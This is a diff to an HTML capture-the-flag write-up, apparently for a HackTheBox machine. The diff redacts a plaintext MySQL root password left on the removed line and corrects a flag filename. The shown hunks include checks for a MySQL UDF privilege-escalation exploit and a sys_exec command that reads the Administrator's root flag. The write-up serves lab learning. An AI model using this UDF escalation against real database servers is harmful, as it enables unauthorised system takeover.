@@ -623,7 +623,7 @@ C:\MySQL\bin\mysql.exe -u root -p&lt;redacted&gt; &lt; &quot;C:\ProgramData\HTB 
 <blockquote>
 <p>Validating the prerequisites</p>
 </blockquote>
-<pre><code class="language-bash">C:\&gt;echo [GATE 1] Service Context &amp; sc qc MySQL80 &amp; echo. &amp; echo [GATE 2] MySQL Architecture &amp; C:\MySQL\bin\mysql.exe -u root -pHTB@irw4ys_DB!2026 -e &quot;SELECT @@version, @@version_compile_machine, @@plugin_dir;&quot; &amp; echo. &amp; echo [GATE 3] ACL Plugin Dir &amp; icacls &quot;C:\MySQL\lib\plugin&quot;
+<pre><code class="language-bash">C:\&gt;echo [GATE 1] Service Context &amp; sc qc MySQL80 &amp; echo. &amp; echo [GATE 2] MySQL Architecture &amp; C:\MySQL\bin\mysql.exe -u root -p&lt;redacted&gt; -e &quot;SELECT @@version, @@version_compile_machine, @@plugin_dir;&quot; &amp; echo. &amp; echo [GATE 3] ACL Plugin Dir &amp; icacls &quot;C:\MySQL\lib\plugin&quot;
 </code></pre>
 <ul>
 <li>This checks every prerequisite the UDF exploit needs.</li>
@@ -825,7 +825,7 @@ mysql: [Warning] Using a password on the command line interface can be insecure.
 sys_exec('type C:\\Users\\Administrator\\Desktop\\root.txt &gt; C:\\Temp\\root.txt')
 0
 
-C:\Temp&gt;type C:\Temp\root_flag.txt
+C:\Temp&gt;type C:\Temp\root.txt
 type C:\Temp\root.txt
 &lt;redacted&gt;
 </code></pre>
